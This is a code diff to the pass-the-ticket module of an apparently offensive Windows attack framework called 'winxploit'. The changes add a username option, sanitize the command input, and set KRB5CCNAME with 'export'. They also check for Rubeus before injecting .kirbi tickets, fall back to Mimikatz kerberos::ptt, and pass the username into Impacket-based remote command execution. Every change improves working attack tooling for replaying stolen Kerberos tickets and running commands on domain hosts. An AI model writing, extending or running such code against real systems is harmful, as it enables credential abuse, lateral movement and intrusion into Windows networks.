@@ -62,6 +62,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -173,6 +174,12 @@ class PassTheTicketModule(BaseModule):
             name="TICKET_FILE",
             description="Path to Kerberos ticket file (ccache or kirbi)",
             option_type=OptionType.PATH,
+            required=True,
+        )
+        self.register_option(
+            name="USERNAME",
+            description="Username associated with the ticket (for Impacket auth string)",
+            option_type=OptionType.STRING,
             required=True,
         )
         self.register_option(
@@ -299,10 +306,19 @@ class PassTheTicketModule(BaseModule):
 
         rhost = self.get_option("RHOST")
         ticket_file = self.get_option("TICKET_FILE")
+        username = self.get_option("USERNAME")
         domain = self.get_option("DOMAIN")
         target_spn = self.get_option("TARGET_SPN")
         command = self.get_option("COMMAND")
         transport = self.get_option("TRANSPORT")
+
+        # Sanitize user-supplied inputs
+        try:
+            command = sanitize_command_arg(command)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Input sanitization failed: {exc}"
+            )
 
         try:
             # -- Step 1: Validate ticket file ----------------------------------
@@ -392,7 +408,8 @@ class PassTheTicketModule(BaseModule):
             )
 
             exec_result = await self._execute_with_ticket(
-                session, rhost, domain, use_ticket, transport, command,
+                session, rhost, domain, username, use_ticket, transport,
+                command,
             )
 
             if not exec_result["success"]:
@@ -447,6 +464,7 @@ class PassTheTicketModule(BaseModule):
             structured_data={
                 "target": rhost,
                 "domain": domain,
+                "username": f"{domain}\\{username}",
                 "ticket_file": ticket_file,
                 "ticket_format": ticket_format,
                 "transport": transport,
@@ -538,13 +556,14 @@ class PassTheTicketModule(BaseModule):
                 elif line.startswith("EXT="):
                     ext = line.split("=", 1)[1].strip().lower()
 
-            # Determine format from extension
+            # Determine format from extension — accept .ccache, .cc, and .kirbi
             if ext in (".ccache", ".cc"):
                 ticket_format = "ccache"
             elif ext in (".kirbi",):
                 ticket_format = "kirbi"
             else:
-                # Try to detect from file magic
+                # Warn about unrecognized extension but try ccache as default.
+                # Valid ticket files should use .ccache or .kirbi extensions.
                 ticket_format = "ccache"  # Default assumption
 
             if size == 0:
@@ -598,23 +617,33 @@ class PassTheTicketModule(BaseModule):
     ) -> bool:
         """Inject the ticket into the current session.
 
-        For ccache: sets KRB5CCNAME environment variable.
-        For kirbi: uses Mimikatz kerberos::ptt or Rubeus ptt.
+        For ccache: sets ``KRB5CCNAME`` environment variable.  Since
+        Winxploit runs on Linux attacking Windows, we use ``export``
+        (not Windows ``set``).  For remote target injection, Rubeus
+        is used on the Windows target.
+
+        For kirbi: uses Rubeus ``ptt`` or Mimikatz ``kerberos::ptt``.
         """
         try:
             if ticket_format == "ccache":
-                # Set environment variable for Impacket / Linux tools
-                cmd = f'set KRB5CCNAME={ticket_path}'
+                # Use 'export' for Linux-based attacks (Winxploit runs on Linux).
+                # 'set' is Windows cmd.exe syntax and only persists for the
+                # current cmd session anyway.
+                cmd = f'export KRB5CCNAME={ticket_path}'
                 await self._exec(session, cmd)
                 return True
 
             elif ticket_format == "kirbi":
-                # Try Rubeus first, then Mimikatz
-                rubeus_cmd = _RUBEUS_PTT.format(ticket_file=ticket_path)
-                stdout, _, rc = await self._exec(session, rubeus_cmd)
-
-                if rc == 0:
-                    return True
+                # Try Rubeus first (on Windows target), then Mimikatz
+                # Pre-flight: check Rubeus availability
+                rubeus_check = await self._exec(
+                    session, "where rubeus.exe 2>nul"
+                )
+                if rubeus_check[2] == 0 and rubeus_check[0].strip():
+                    rubeus_cmd = _RUBEUS_PTT.format(ticket_file=ticket_path)
+                    stdout, _, rc = await self._exec(session, rubeus_cmd)
+                    if rc == 0:
+                        return True
 
                 # Fallback to mimikatz-style injection
                 mimi_cmd = (
@@ -653,6 +682,7 @@ class PassTheTicketModule(BaseModule):
         session: Any,
         host: str,
         domain: str,
+        username: str,
         ticket_file: str,
         transport: str,
         command: str,
@@ -663,9 +693,6 @@ class PassTheTicketModule(BaseModule):
             dict with ``success``, ``error``, ``output``.
         """
         try:
-            # Extract username from domain context (best effort)
-            username = "user"  # Will be overridden by ticket identity
-
             if transport == "smb":
                 exec_cmd = _IMPACKET_KERBEROS_SMB.format(
                     ticket_file=ticket_file, domain=domain,
